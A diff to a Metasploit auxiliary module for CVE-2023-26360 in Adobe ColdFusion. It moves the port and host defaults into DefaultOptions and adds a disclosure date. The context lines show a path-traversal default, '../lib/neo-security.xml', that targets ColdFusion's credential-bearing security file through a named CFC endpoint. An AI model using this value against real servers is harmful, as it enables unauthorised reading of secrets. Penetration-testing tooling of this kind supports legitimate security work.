@@ -29,6 +29,11 @@ class MetasploitModule < Msf::Auxiliary
           ['CVE', '2023-26360'],
           ['URL', 'https://attackerkb.com/topics/F36ClHTTIQ/cve-2023-26360/rapid7-analysis']
         ],
+        'DisclosureDate' => '2023-03-14',
+        'DefaultOptions' => {
+          'RPORT' => 8500,
+          'RHOST' => '0.0.0.0'
+        },
         'Notes' => {
           'Stability' => [CRASH_SAFE],
           'SideEffects' => [ARTIFACTS_ON_DISK, IOC_IN_LOGS],
@@ -39,8 +44,6 @@ class MetasploitModule < Msf::Auxiliary
 
     register_options(
       [
-        Opt::RPORT(8500),
-        Opt::RHOST('0.0.0.0'),
         OptBool.new('STORE_LOOT', [false, 'Store the target file as loot', true]),
         OptString.new('TARGETFILE', [true, 'The target file to read, relative to the wwwroot folder.', '../lib/neo-security.xml']),
         OptString.new('CFC_ENDPOINT', [true, 'The target ColdFusion Component (CFC) endpoint', '/CFIDE/wizards/common/utils.cfc']),
